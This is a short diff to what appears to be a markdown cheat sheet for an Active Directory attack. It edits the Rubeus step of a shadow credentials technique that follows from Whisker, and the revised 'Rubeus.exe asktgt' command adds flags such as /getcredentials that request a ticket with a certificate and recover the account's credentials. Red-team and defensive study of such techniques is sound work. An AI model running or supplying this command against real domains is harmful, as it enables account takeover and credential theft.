@@ -34,8 +34,8 @@ get-netcomputer <target>
 
 # Step two - Rubeus
 
-* Request a TGT 
+* Run the Rubeus command detailed by Whisker 
 
 ```
-Rubeus.exe asktgt /user:<target> /certificate:<certificate> /password:<password> /nowrap
+Rubeus.exe asktgt /user:<target> /certificate:<certificate> /password:<password> /domain:<domain> /dc:<dc> /getcredentials /show /nowrap
 ```
